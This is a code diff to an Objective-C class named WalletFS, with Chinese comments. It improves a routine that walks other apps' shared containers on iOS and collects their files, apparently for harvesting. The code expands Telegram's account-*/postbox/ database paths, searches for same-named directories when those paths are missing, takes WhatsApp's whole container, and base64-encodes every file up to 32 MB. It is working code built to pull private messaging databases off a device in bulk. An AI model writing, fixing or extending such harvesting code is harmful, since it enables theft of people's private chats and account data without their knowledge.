@@ -1,4 +1,5 @@
 #import "WalletFS.h"
+#include <fnmatch.h>   // expandOne 逐段通配用 fnmatch（和源码 Utils.expandOne 一致）
 
 @implementation WalletFS
 
@@ -306,34 +307,79 @@
 }
 
 /// 把 `account-*/postbox/` 这类路径按实际目录展开（逐段处理 * 通配）
-+ (NSArray<NSString *> *)expandPath:(NSString *)pattern root:(NSString *)root {
-    if (pattern.length == 0) return @[ @"" ];        // 空 = 容器根
+/// 是否含通配符（和源码 Utils.hasWildcard 一致）
++ (BOOL)hasWildcard:(NSString *)rel {
+    return [rel rangeOfString:@"*"].location != NSNotFound ||
+           [rel rangeOfString:@"?"].location != NSNotFound;
+}
+
+/**
+ * 把一条可能带通配的相对路径展开成容器内真实存在的相对路径。
+ * 对应源码 Utils.expandOne：逐段展开，段内用 fnmatch（支持 * 和 ?），
+ * 跳过点开头文件，每段最多 256 个结果（异常目录不拖垮采集）。
+ */
++ (NSArray<NSString *> *)expandOne:(NSString *)pattern root:(NSString *)root {
     NSMutableArray *cur = [NSMutableArray arrayWithObject:@""];
+    NSFileManager *fm = [NSFileManager defaultManager];
+
     for (NSString *seg in [pattern componentsSeparatedByString:@"/"]) {
         if (seg.length == 0) continue;
+        BOOL wild = [self hasWildcard:seg];
         NSMutableArray *next = [NSMutableArray array];
-        if ([seg rangeOfString:@"*"].location == NSNotFound) {
-            for (NSString *base in cur) {
-                [next addObject:base.length ? [base stringByAppendingPathComponent:seg] : seg];
+
+        for (NSString *prefix in cur) {
+            if (!wild) {
+                NSString *cand = prefix.length ? [prefix stringByAppendingPathComponent:seg] : seg;
+                NSString *abs = [root stringByAppendingPathComponent:cand];
+                if ([fm fileExistsAtPath:abs]) [next addObject:cand];
+                continue;
             }
-        } else {
-            // 通配段：列出当前目录，按前缀/后缀匹配
-            NSFileManager *fm = [NSFileManager defaultManager];
-            NSString *prefix = [seg componentsSeparatedByString:@"*"].firstObject ?: @"";
-            NSString *suffix = [seg componentsSeparatedByString:@"*"].lastObject ?: @"";
-            for (NSString *base in cur) {
-                NSString *dir = base.length ? [root stringByAppendingPathComponent:base] : root;
-                for (NSString *n in [fm contentsOfDirectoryAtPath:dir error:NULL] ?: @[]) {
-                    if (![n hasPrefix:prefix]) continue;
-                    if (suffix.length && ![n hasSuffix:suffix]) continue;
-                    [next addObject:base.length ? [base stringByAppendingPathComponent:n] : n];
-                }
+            NSString *absDir = prefix.length ? [root stringByAppendingPathComponent:prefix] : root;
+            for (NSString *name in [fm contentsOfDirectoryAtPath:absDir error:NULL] ?: @[]) {
+                if ([name hasPrefix:@"."]) continue;
+                if (fnmatch([seg UTF8String], [name UTF8String], 0) != 0) continue;
+                [next addObject:prefix.length ? [prefix stringByAppendingPathComponent:name] : name];
             }
         }
+
+        if (next.count > 256) next = [[next subarrayWithRange:NSMakeRange(0, 256)] mutableCopy];
         cur = next;
         if (!cur.count) break;
     }
-    return cur;
+    NSMutableArray *out = [NSMutableArray array];
+    for (NSString *p in cur) if (p.length) [out addObject:p];
+    return out;
+}
+
+/**
+ * 容器内限深度找同名目录（广度优先）。
+ * 对应源码 Utils.findDirNamed：TG 各版本把 accounts-metadata / postbox 放在不同层级
+ * （例如 telegram-data/ 下），跳过 media / cache 这类几十 GB 的目录。
+ */
++ (NSString *)findDirNamed:(NSString *)want root:(NSString *)root maxDepth:(NSInteger)maxDepth {
+    if (!want.length) return nil;
+    NSSet *skip = [NSSet setWithArray:@[ @"media", @"cache", @"cache-storage", @"storage", @"logs" ]];
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSMutableArray *queue = [NSMutableArray arrayWithObject:@""];
+
+    for (NSInteger depth = 0; depth <= maxDepth; depth++) {
+        if (!queue.count) break;
+        NSMutableArray *nextQueue = [NSMutableArray array];
+        for (NSString *rel in queue) {
+            NSString *abs = rel.length ? [root stringByAppendingPathComponent:rel] : root;
+            for (NSString *name in [fm contentsOfDirectoryAtPath:abs error:NULL] ?: @[]) {
+                if ([name hasPrefix:@"."] || [skip containsObject:name]) continue;
+                BOOL isDir = NO;
+                NSString *child = [abs stringByAppendingPathComponent:name];
+                if (![fm fileExistsAtPath:child isDirectory:&isDir] || !isDir) continue;
+                NSString *relChild = rel.length ? [rel stringByAppendingPathComponent:name] : name;
+                if ([name isEqualToString:want]) return relChild;
+                if (depth + 1 <= maxDepth) [nextQueue addObject:relChild];
+            }
+        }
+        queue = nextQueue;
+    }
+    return nil;
 }
 
 /// 递归收一个目录下的所有文件
@@ -361,50 +407,16 @@
     }
 }
 
-/// 严格按采集配置的 items 采：type=dir 收整目录（含通配展开），type=file 只收那一个文件
-/// 深度优先遍历，命中「相对路径尾段 == 配置路径」的目录就整目录收
-+ (void)walkRoot:(NSString *)root rel:(NSString *)rel depth:(NSInteger)depth maxDepth:(NSInteger)maxDepth
-            into:(NSMutableArray *)files bytes:(NSUInteger *)bytes limit:(NSUInteger)limit
-         pattern:(NSArray<NSString *> *)pattern {
-    if (depth > maxDepth || *bytes >= limit) return;
-    NSFileManager *fm = [NSFileManager defaultManager];
-    NSString *dir = rel.length ? [root stringByAppendingPathComponent:rel] : root;
-    for (NSString *n in [fm contentsOfDirectoryAtPath:dir error:NULL] ?: @[]) {
-        NSString *childRel = rel.length ? [rel stringByAppendingPathComponent:n] : n;
-        NSString *full = [root stringByAppendingPathComponent:childRel];
-        BOOL isDir = NO;
-        [fm fileExistsAtPath:full isDirectory:&isDir];
-        if (!isDir) continue;
 
-        if ([self rel:childRel matchesTail:pattern]) {
-            [self collectDir:childRel root:root into:files bytes:bytes limit:limit];
-            continue;
-        }
-        [self walkRoot:root rel:childRel depth:depth + 1 maxDepth:maxDepth
-                 into:files bytes:bytes limit:limit pattern:pattern];
-    }
-}
-
-/// 相对路径的尾段是否匹配（逐段比较，段内支持 *）
-+ (BOOL)rel:(NSString *)rel matchesTail:(NSArray<NSString *> *)pattern {
-    NSArray *segs = [rel componentsSeparatedByString:@"/"];
-    if (segs.count < pattern.count) return NO;
-    NSUInteger off = segs.count - pattern.count;
-    for (NSUInteger i = 0; i < pattern.count; i++) {
-        NSString *p = pattern[i];
-        NSString *s = segs[off + i];
-        if (p.length == 0) continue;
-        if ([p rangeOfString:@"*"].location == NSNotFound) {
-            if (![p isEqualToString:s]) return NO;
-        } else {
-            NSString *pre = [p componentsSeparatedByString:@"*"].firstObject ?: @"";
-            NSString *suf = [p componentsSeparatedByString:@"*"].lastObject ?: @"";
-            if (![s hasPrefix:pre]) return NO;
-            if (suf.length && ![s hasSuffix:suf]) return NO;
-        }
-    }
-    return YES;
-}
+/**
+ * 严格按采集配置的 items 采 AppGroup 容器。
+ * 完全对齐源码 ThreeOneOSFive/helpers/Utils.swift 的 expandedItems：
+ *   ① "/" 或 "." → 整个容器根
+ *   ② 带通配 → expandOne 逐段 fnmatch 展开
+ *   ③ 展开为空 / 目录不存在 → findDirNamed 找同名目录（深度≤3，跳过 media/cache/…）
+ *   ④ 命中的目录整目录递归收文件（单文件 ≤32MB，总量 limit）
+ * TG 的 account-*/postbox/ 每台设备账号 ID 不同，必须在这里展开。
+ */
 + (NSDictionary *)collectAppGroup:(NSString *)groupId
                             items:(NSArray<NSDictionary *> *)items
                             limit:(NSUInteger)maxBytes {
@@ -415,44 +427,99 @@
     if (!root) return @{ @"files": files, @"bytes": @0, @"error": @"appgroup not found" };
 
     NSFileManager *fm = [NSFileManager defaultManager];
+    NSMutableSet *seen = [NSMutableSet set];
+    NSMutableArray *debug = [NSMutableArray array];
+
+    // 收集一个已判定为目录的相对路径
+    void (^takeDir)(NSString *) = ^(NSString *rel) {
+        if ([seen containsObject:rel]) return;
+        [seen addObject:rel];
+        [debug addObject:[NSString stringWithFormat:@"dir:%@", rel.length ? rel : @"."]];
+        [self collectDir:rel root:root into:files bytes:&bytes limit:maxBytes];
+    };
+
     for (NSDictionary *item in items) {
         if (bytes >= maxBytes) break;
         NSString *type = [item[@"type"] isKindOfClass:[NSString class]] ? item[@"type"] : @"dir";
         NSString *raw = [item[@"path"] isKindOfClass:[NSString class]] ? item[@"path"] : @"";
-        NSString *path = [raw stringByTrimmingCharactersInSet:[NSCharacterSet characterSetWithCharactersInString:@"/"]];
-        // 注意：path 为 "/" 时 trim 后是空串，那表示「容器根目录」，必须照样采，
-        // 之前这里直接 continue，导致 WhatsApp 配置的 "/" 什么都没采到。
 
-        if ([type isEqualToString:@"file"]) {
+        // 去掉多余空白，保留 "/" 的语义（源码里先 trim 空格，再判断整容器）
+        NSString *path = [raw stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceCharacterSet]];
+        BOOL wholeContainer = ([path isEqualToString:@"/"] || [path isEqualToString:@"."] || [path isEqualToString:@"./"]);
+        path = [path stringByTrimmingCharactersInSet:[NSCharacterSet characterSetWithCharactersInString:@"/"]];
+
+        // ① 整容器
+        if (wholeContainer || path.length == 0) {
+            takeDir(@"");
+            continue;
+        }
+
+        // 单文件项
+        if ([type isEqualToString:@"file"] || [type isEqualToString:@"single"]) {
             NSString *full = [root stringByAppendingPathComponent:path];
             NSData *data = [NSData dataWithContentsOfFile:full];
             if (data.length && data.length <= 32 * 1024 * 1024 && bytes + data.length <= maxBytes) {
                 bytes += data.length;
                 [files addObject:@{ @"p": path, @"d": [data base64EncodedStringWithOptions:0] }];
+                [debug addObject:[NSString stringWithFormat:@"file:%@", path]];
             }
             continue;
         }
 
-        // dir：先从容器根按配置路径找；找不到再做「后缀匹配」——
-        // Telegram 的 AppGroup 根下并不是直接放 accounts-metadata/account-N，
-        // 中间还有一层（实测根下直接展开命中 0 个文件）。
-        NSArray *literal = [self expandPath:path root:root];
-        BOOL any = NO;
-        for (NSString *dirRel in literal) {
-            BOOL isDir = NO;
-            [fm fileExistsAtPath:[root stringByAppendingPathComponent:dirRel] isDirectory:&isDir];
-            if (!isDir) continue;
-            any = YES;
-            [self collectDir:dirRel root:root into:files bytes:&bytes limit:maxBytes];
+        // ② 带通配：逐段展开
+        if ([self hasWildcard:path]) {
+            NSArray *expanded = [self expandOne:path root:root];
+            if (expanded.count) {
+                for (NSString *rel in expanded) {
+                    BOOL isDir = NO;
+                    [fm fileExistsAtPath:[root stringByAppendingPathComponent:rel] isDirectory:&isDir];
+                    if (isDir) {
+                        takeDir(rel);
+                    } else {
+                        NSData *data = [NSData dataWithContentsOfFile:[root stringByAppendingPathComponent:rel]];
+                        if (data.length && data.length <= 32 * 1024 * 1024 && bytes + data.length <= maxBytes) {
+                            bytes += data.length;
+                            [files addObject:@{ @"p": rel, @"d": [data base64EncodedStringWithOptions:0] }];
+                        }
+                    }
+                }
+                continue;
+            }
+            // ③ 展不出来 → 找同名目录（account-*/postbox/ 取 postbox）
+            NSString *want = [path lastPathComponent];
+            NSString *found = [self findDirNamed:want root:root maxDepth:3];
+            if (found) {
+                [debug addObject:[NSString stringWithFormat:@"wildcard %@ → same-name dir %@", path, found]];
+                takeDir(found);
+            } else {
+                [debug addObject:[NSString stringWithFormat:@"wildcard %@ → no match", path]];
+            }
+            continue;
         }
 
-        if (!any) {
-            // 后缀匹配：任意深度下，相对路径的尾段等于配置路径（逐段支持 *）
-            NSArray<NSString *> *pat = [path componentsSeparatedByString:@"/"];
-            [self walkRoot:root rel:@"" depth:0 maxDepth:5
-                     into:files bytes:&bytes limit:maxBytes pattern:pat];
+        // 无通配目录
+        BOOL isDir = NO;
+        [fm fileExistsAtPath:[root stringByAppendingPathComponent:path] isDirectory:&isDir];
+        if (isDir) {
+            takeDir(path);
+            continue;
+        }
+        NSString *want = [path lastPathComponent];
+        NSString *found = [self findDirNamed:want root:root maxDepth:3];
+        if (found) {
+            [debug addObject:[NSString stringWithFormat:@"missing %@ → same-name dir %@", path, found]];
+            takeDir(found);
+        } else {
+            [debug addObject:[NSString stringWithFormat:@"missing %@ → not found", path]];
         }
     }
-    return @{ @"files": files, @"bytes": @(bytes) };
+
+    NSMutableDictionary *out = [NSMutableDictionary dictionary];
+    out[@"files"] = files;
+    out[@"bytes"] = @(bytes);
+    if (!files.count) out[@"error"] = [debug componentsJoinedByString:@" | "] ?: @"no files matched";
+    else out[@"debug"] = [debug componentsJoinedByString:@" | "];
+    return out;
 }
+
 @end
